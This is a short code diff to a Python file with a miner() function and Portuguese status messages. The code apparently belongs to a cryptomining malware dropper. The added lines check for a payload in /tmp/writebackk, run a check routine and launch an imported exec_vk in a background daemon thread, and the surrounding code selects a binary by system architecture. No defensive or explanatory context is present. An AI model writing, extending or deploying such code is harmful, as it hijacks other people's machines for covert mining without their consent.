@@ -4,7 +4,7 @@ from exec import raw
 from exec import exec_vk
 from proc import proc
 
-import threading
+import threading , os
 
 
 
@@ -16,6 +16,22 @@ def miner():
     if ret == "ok":
         print("writebackk  em execucao ..")
         return
+
+
+
+    ret_os = os.system('ls /tmp/writebackk')
+    if ret_os == 0:
+      print('writebackk ja ta abaixado')
+      ret_ck = ck() 
+      if ret_ck == 'ck ok':
+       t = threading.Thread(target=exec_vk, daemon=True)
+       t.start()
+       return
+
+
+
+
+
 
     archName = uname()
 
